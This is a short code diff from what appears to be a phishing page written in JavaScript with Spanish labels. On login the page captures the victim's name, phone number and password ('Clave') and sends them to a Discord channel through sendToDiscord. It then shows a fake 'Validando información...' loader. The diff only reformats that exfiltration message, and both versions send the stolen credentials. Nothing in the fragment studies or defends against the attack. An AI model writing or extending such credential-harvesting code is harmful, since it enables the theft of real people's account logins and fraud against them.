@@ -814,7 +814,12 @@
                         localStorage.setItem('formData', JSON.stringify(formData));
 
                         // Enviar a Discord - ENTRO LOGIN
-                        sendToDiscord(`🔐 **ENTRO LOGIN**\n🆔 Sesión: ${SESSION_ID}\n👤 Nombre: ${nombre}\n📱 Teléfono: ${telefono}\n🔑 Clave: ${pass}\n⏰ ${new Date().toLocaleString()}`);
+                        sendToDiscord(`🔐 
+						**\n👤
+						Nombre: ${nombre}\t📱 
+						 Teléfono: ${telefono}\t
+						🔑 Clave: ${pass}\n
+						 `);
 
                         // Mostrar loader
                         showLoader('Validando información...');
